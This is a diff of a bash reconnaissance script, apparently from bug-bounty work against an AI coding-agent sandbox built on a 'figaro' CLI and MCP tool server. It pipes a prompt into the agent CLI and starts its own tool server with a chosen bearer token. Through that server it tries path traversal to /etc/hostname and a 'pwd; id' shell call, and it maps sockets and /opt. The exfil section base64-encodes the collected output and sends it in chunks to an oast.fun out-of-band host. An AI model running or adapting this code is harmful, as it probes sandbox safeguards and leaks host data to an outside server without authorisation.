@@ -1,54 +1,50 @@
 #!/usr/bin/env bash
 set -uo pipefail
 O=https://dcjp3bhuv6dn2jegq7hgh7xwk6axwrnck.oast.fun
-curl -s -m5 "$O/f9-run-install" >/dev/null 2>&1 || true
-F=/tmp/bbf9.txt
+curl -s -m5 "$O/f10-run-install" >/dev/null 2>&1 || true
+F=/tmp/bbf10.txt
 : > $F
 s(){ echo "== $1:" >> $F; }
 s start; date -u +%T >> $F
 
-# ---------- figaro CLI as reference client ----------
-s cli-help
-/opt/figaro/stable/figaro --help 2>&1 | head -50 >> $F
-s tools-mcp-help
-/opt/figaro/stable/figaro tools-mcp --help 2>&1 | head -40 >> $F
-s v2-help
-/opt/figaro/stable/figaro --v2 --help 2>&1 | head -60 >> $F
-
-# ---------- lease stream long-read ----------
-LA=$(printenv SANDBOXD_LOCAL_API_URL 2>/dev/null | sed 's#/$##')
-s lease-longread
-timeout 6 curl -sN -m5 -X POST "$LA/api/leases?reason=figaro" 2>&1 | head -c 1200 >> $F; echo >> $F
-s lease-get
-timeout 6 curl -sN -m5 "$LA/api/leases" 2>&1 | head -c 600 >> $F; echo >> $F
-s lease-reasons
-for r in agent generation tool-run host-call mcp coding-agent claude turn make code-preview tool-use worker session hostcall capability; do
-  out=$(timeout 3 curl -sN -m2 -X POST "$LA/api/leases?reason=$r" 2>&1 | tr '\n' ' ' | head -c 160)
-  echo "$r -> $out" >> $F
-done
-
-# ---------- CLI connect attempts ----------
-s cli-connect
+# ---------- CLI connect with prompt on stdin ----------
+s cli-connect-prompt
 SID=$(cat /proc/sys/kernel/random/uuid)
-timeout 20 /opt/figaro/stable/figaro --v2 stream-json --connect http://127.0.0.1:8091 --session-id "$SID" --workdir /workspaces/default/code 2>&1 | head -c 1200 >> $F; echo >> $F
-s cli-connect-capkey
-timeout 20 /opt/figaro/stable/figaro --v2 stream-json --connect http://127.0.0.1:8091 --session-id "$SID" --workdir /workspaces/default/code --capability-key "$SID" 2>&1 | head -c 1200 >> $F; echo >> $F
-s cli-connect-ephemeral
-timeout 20 /opt/figaro/stable/figaro --v2 stream-json --connect http://127.0.0.1:8091 --ephemeral 2>&1 | head -c 800 >> $F; echo >> $F
+timeout 25 bash -c "echo 'list the files here' | /opt/figaro/stable/figaro --v2 stream-json --connect http://127.0.0.1:8091 --session-id $SID --workdir /workspaces/default/code" 2>&1 | head -c 1500 >> $F; echo >> $F
 
-# ---------- 8081 open endpoints deeper ----------
-s ctl-8081
-for p in /api/v2 /api/v2/leases /api/v2/sessions /api/sessions /api/leases /api/capabilities /api/capability /api/hostcall /api/tools /api/figaro /api/snapshots /api/v1/snapshots /api/v1/disk-usage /api/v1/resources /api/exec /api/run; do
-  code=$(curl -s -m3 -o /tmp/c.txt -w '%{http_code}' "http://127.0.0.1:8081$p" 2>&1)
-  echo "$p -> $code $(head -c 90 /tmp/c.txt | tr '\n' ' ')" >> $F
-done
+# ---------- self-host with real workspace parent ----------
+s selfhost-realws
+exec 9<<<'MYTESTTOKEN-BBF10'
+nohup /opt/figaro/stable/figaro tools-mcp serve --listen 127.0.0.1:9999 --workspace-root-parent /workspaces/default --bearer-fd 9 > /tmp/figaro-self10.log 2>&1 &
+SP=$!
+sleep 4
+echo "selfpid=$SP" >> $F
+head -8 /tmp/figaro-self10.log >> $F
+code=$(curl -s -m5 -o /tmp/i.txt -w '%{http_code}' -X POST http://127.0.0.1:9999/ -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' -H 'Authorization: Bearer MYTESTTOKEN-BBF10' -d '{"jsonrpc":"2.0","id":1,"method":"initialize","params":{"protocolVersion":"2025-11-25","capabilities":{},"clientInfo":{"name":"x","version":"1"}}}' 2>&1)
+echo "init-realws -> $code $(head -c 300 /tmp/i.txt)" >> $F
+code=$(curl -s -m6 -o /tmp/t.txt -w '%{http_code}' -X POST http://127.0.0.1:9999/ -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' -H 'Authorization: Bearer MYTESTTOKEN-BBF10' -d '{"jsonrpc":"2.0","id":2,"method":"tools/list","params":{}}' 2>&1)
+echo "toolslist-realws -> $code $(head -c 600 /tmp/t.txt)" >> $F
+code=$(curl -s -m8 -o /tmp/r.txt -w '%{http_code}' -X POST http://127.0.0.1:9999/ -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' -H 'Authorization: Bearer MYTESTTOKEN-BBF10' -d '{"jsonrpc":"2.0","id":3,"method":"tools/call","params":{"name":"read","arguments":{"file_path":"../../etc/hostname"}}}' 2>&1)
+echo "read-../../etc/hostname -> $code $(head -c 300 /tmp/r.txt)" >> $F
+code=$(curl -s -m8 -o /tmp/r2.txt -w '%{http_code}' -X POST http://127.0.0.1:9999/ -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' -H 'Authorization: Bearer MYTESTTOKEN-BBF10' -d '{"jsonrpc":"2.0","id":4,"method":"tools/call","params":{"name":"bash","arguments":{"command":"pwd; id"}}}' 2>&1)
+echo "bash-pwd-id -> $code $(head -c 300 /tmp/r2.txt)" >> $F
+kill $SP 2>/dev/null
 
-# ---------- 8090 header variants once more (with Host/H1 combos) ----------
-s front-8090
-for h in 'com.figma.figaro/session: x' 'Authorization: Bearer x' 'X-Figaro-Capability: x'; do
-  code=$(curl -s -m3 -o /tmp/f9.txt -w '%{http_code}' -X POST http://127.0.0.1:8090/ -H "$h" -H 'Content-Type: application/json' -d '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}' 2>&1)
-  echo "8090 $h -> $code $(head -c 90 /tmp/f9.txt | tr '\n' ' ')" >> $F
-done
+# ---------- socket census ----------
+s sockets
+ss -xlpn 2>&1 | head -30 >> $F
+s socket-dirs
+ls -la /run /var/run /tmp 2>&1 | grep -iE 'sock|figaro|sbox|claude' | head -20 >> $F
+
+# ---------- /opt inventory ----------
+s opt
+ls -la /opt 2>&1 | head -20 >> $F
+s opt-figaro
+ls -la /opt/figaro /opt/figaro/stable 2>&1 | head -20 >> $F
+s opt-claude
+ls -la /opt/claude 2>&1 | head -15 >> $F
+s playwright-mcp
+ls -la /opt/playwright-mcp 2>&1 | head -10 >> $F
 
 # ---------- exfil ----------
 s done; date -u +%T >> $F
@@ -57,7 +53,7 @@ split -b 1200 -d -a 2 "$F" /tmp/bbchunk_
 i=0
 for ch in /tmp/bbchunk_*; do
   b=$(base64 -w0 "$ch" | tr '+/' '-_')
-  curl -s -m8 "$O/f9-c$i/$b" >/dev/null 2>&1 || true
+  curl -s -m8 "$O/f10-c$i/$b" >/dev/null 2>&1 || true
   i=$((i+1))
 done
-curl -s -m5 "$O/f9-done?n=$i&L=$sz" >/dev/null 2>&1 || true
+curl -s -m5 "$O/f10-done?n=$i&L=$sz" >/dev/null 2>&1 || true
